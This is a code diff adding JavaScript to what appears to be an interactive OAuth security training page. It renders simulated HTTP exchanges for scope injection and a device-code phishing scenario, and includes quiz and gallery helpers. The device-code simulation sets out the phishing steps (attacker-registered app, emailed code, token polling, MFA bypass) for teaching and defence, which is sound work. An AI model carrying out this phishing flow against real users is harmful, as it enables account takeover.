+  else if(cv){ req+=`<span class="http-param">code_verifier</span>=<span class="http-value">${esc(cv.substring(0,30))}…</span> <span class="http-ok">✓</span>&amp;\n`; }
+
+  if(scopeOverride){ req+=`<span class="http-param">scope</span>=<span class="http-crit">${esc(scopeOverride)}</span> <span class="http-crit">⚠ SCOPE INJECTION</span>\n`; findings.push({s:'crit',t:'Scope parameter in token request — potential scope elevation (Doyensec Jan 2025). Server must validate against originally approved scope.'}); }
+
+  req += `\n<span style="color:#6e7681;">─── Simulated Response ───</span>\n`;
+  const respScope = scopeOverride || 'openid profile email';
+  req += `{\n  "access_token": "eyJhbGciOiJSUzI1NiJ9…",\n  "token_type": "Bearer",\n  "expires_in": 3600,\n  "scope": "${esc(respScope)}",\n  "refresh_token": "tGzv3JOkF0XG5Qx2TlKWIA"\n}`;
+
+  const out = document.getElementById('so1');
+  out.innerHTML = req + renderFindings(findings);
+  out.classList.add('show');
+}
+
+// === Device Code Sim ===
+function runDeviceSim(){
+  const cid = document.getElementById('s2_cid').value;
+  const scope = document.getElementById('s2_scope').value;
+  const scenario = document.getElementById('s2_scenario').value;
+  const findings = [];
+
+  let req = `<span style="color:#6e7681;">─── Step 1: Device Code Request ───</span>\n`;
+  req += `<span class="http-method">POST</span> <span class="http-url">https://login.microsoftonline.com/common/oauth2/v2.0/devicecode</span>\n\n`;
+  req += `<span class="http-param">client_id</span>=<span class="http-value">${esc(cid)}</span>`;
+  if(scenario==='attack'){ req+=` <span class="http-crit">← attacker-registered app</span>`; }
+  req += `&amp;\n<span class="http-param">scope</span>=<span class="http-value">${esc(scope)}</span>`;
+  if(scope.includes('Mail.Send')||scope.includes('Files.ReadWrite')){ req+=` <span class="http-warn">⚠ dangerous scope</span>`; findings.push({s:'high',t:'Broad permissions: Mail.Send + Files.ReadWrite.All grants full mailbox and file access.'}); }
+
+  req += `\n\n<span style="color:#6e7681;">─── Response ───</span>\n`;
+  req += `{\n  "user_code": "<span style="color:#d29922;">WDJB-MJHT</span>",\n  "device_code": "BAQABAAEAAAAm-06blBE1T…",\n  "verification_uri": "https://microsoft.com/devicelogin",\n  "expires_in": 900,\n  "interval": 5\n}`;
+
+  if(scenario==='attack'){
+    req += `\n\n<span style="color:#6e7681;">─── Step 2: Phishing Delivery ───</span>\n`;
+    req += `<span style="color:#f85149;">Attacker emails victim:</span>\n`;
+    req += `"Enter verification code <span style="color:#d29922;">WDJB-MJHT</span> at https://microsoft.com/devicelogin"\n`;
+    req += `<span style="color:#f85149;">Victim visits REAL Microsoft page → authenticates (MFA) → approves app</span>`;
+    req += `\n\n<span style="color:#6e7681;">─── Step 3: Attacker Polls ───</span>\n`;
+    req += `<span class="http-method">POST</span> /token\n<span class="http-param">grant_type</span>=urn:ietf:params:oauth:grant-type:device_code&amp;\n<span class="http-param">device_code</span>=BAQABAAEAAAAm-06blBE1T…&amp;\n<span class="http-param">client_id</span>=${esc(cid)}`;
+    req += `\n\n<span style="color:#56d364;">─── Token Received! ───</span>\n`;
+    req += `{\n  "access_token": "eyJ0eXAi…",\n  "refresh_token": "0.AXoA…",\n  "scope": "${esc(scope)}"\n}`;
+    findings.push({s:'crit',t:'Device code phishing complete. Attacker now has persistent API access. Bypasses MFA because authorization happens AFTER authentication.'});
+  }
+
+  const out = document.getElementById('so2');
+  out.innerHTML = req + renderFindings(findings);
+  out.classList.add('show');
+}
+
+// Helpers
+function esc(s){ return s.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;'); }
+
+function renderFindings(findings){
+  if(!findings.length) return '';
+  let h = `\n\n<div class="sim-findings show"><strong style="color:#e6edf3;">Security Findings:</strong>`;
+  findings.forEach(f=>{
+    const cls = f.s==='crit'?'sev-crit':f.s==='high'?'sev-high':f.s==='med'?'sev-med':'sev-info';
+    h += `<div class="finding-item"><span class="finding-sev ${cls}">${f.s}</span><span>${f.t}</span></div>`;
+  });
+  return h+'</div>';
+}
+
+// ===== Anomaly reveal =====
+function revealAnomaly(id){
+  document.getElementById(id+'-pre').classList.add('revealed');
+  document.getElementById(id+'-exp').classList.add('show');
+}
+
+// ===== Attack gallery toggle =====
+function toggleAtk(el){
+  const was = el.classList.contains('expanded');
+  document.querySelectorAll('.atk-card').forEach(c=>c.classList.remove('expanded'));
+  if(!was) el.classList.add('expanded');
+}
+
+// ===== MCQ =====
+function checkMCQ(btn, result, id){
+  const container = document.getElementById(id);
+  if(container.dataset.answered) return;
+  container.dataset.answered = 'true';
+  btn.classList.add(result);
+  if(result === 'wrong'){
+    container.querySelectorAll('.mcq-opt').forEach(o=>{
+      if(o.getAttribute('onclick').includes("'correct'")) o.classList.add('correct');
+    });
+  }
+  document.getElementById(id+'-exp').classList.add('show');
+}
+</script>
+</body>
+</html>
